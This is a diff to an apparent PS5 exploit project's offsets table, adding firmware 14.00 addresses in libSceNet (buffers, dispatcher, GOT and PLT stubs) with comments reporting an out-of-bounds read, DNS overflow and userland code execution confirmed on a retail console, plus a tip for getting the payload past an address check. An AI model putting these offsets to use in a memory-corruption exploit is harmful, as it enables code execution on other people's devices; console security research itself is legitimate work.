@@ -57,6 +57,41 @@ _SCENET_13_20 = {
     'get_sysctl':     0x2D430,
 }
 
+# 14.00 — OOB read + DNS overflow + userland notification RCE confirmed on a
+# retail PS5 (2026-12-22, poc.py --firmware 14.00). buf_recv was derived
+# on-target from the Exchange-1 leak (13.20's 0x49170 + 0x118 of struct drift);
+# all other values re-derived from the 14.00 libSceNet.sprx in rizin. The
+# relapse kernel exploit is patched on 14.00, so exploit.py's full chain is not
+# supported here — this entry drives vuln_test.py and poc.py (the userland PoC).
+# Note: craft_exploit must offer a GLOBAL-unicast IA_ADDR (2001:db8::1); 14.00's
+# OPT_IA_ADDR accept gate rejects link-local, which blocks the whole chain.
+_SCENET_14_00 = {
+    'buf_recv':       0x49288,
+    'buf_hdr':        0x49260,
+    'data_start':     0x49278,
+    'timer_mgr':      0x65228,
+    'session_head':   0x65218,
+    'dispatcher':     0x19090,
+    'sendnotif':      0x17020,
+    'build_request':  0x1E8E0,
+    'pool_start':     0x440A8,
+    'pool_end':       0x640A4,
+    'n_align':        0x4000,
+    'n_range':        (0x800000000, 0x840000000),
+
+    'got_memset':     0x40700,
+    'got_close':      0x40708,
+
+    # libSceNet PLT stubs (import table re-ordered vs 13.20 — re-derived by NID)
+    'plt_memcpy':     0x31480,
+    'plt_socketex':   0x314E0,
+    'plt_bind':       0x314F0,
+    'plt_listen':     0x31500,
+    'plt_accept':     0x31510,
+    'plt_read':       0x31640,
+    'plt_usleep':     0x31700,
+}
+
 _SCENET_4_03 = {
     'buf_recv':       0x45170,
     'buf_hdr':        0x45148,
@@ -444,6 +479,7 @@ SCENET = {
     '13.40': _SCENET_13_20,
     '13.42': _SCENET_13_20,
     '13.60': _SCENET_13_20,
+    '14.00': _SCENET_14_00,
 }
 
 # ═══════════════════════════════════════════════════════════════════
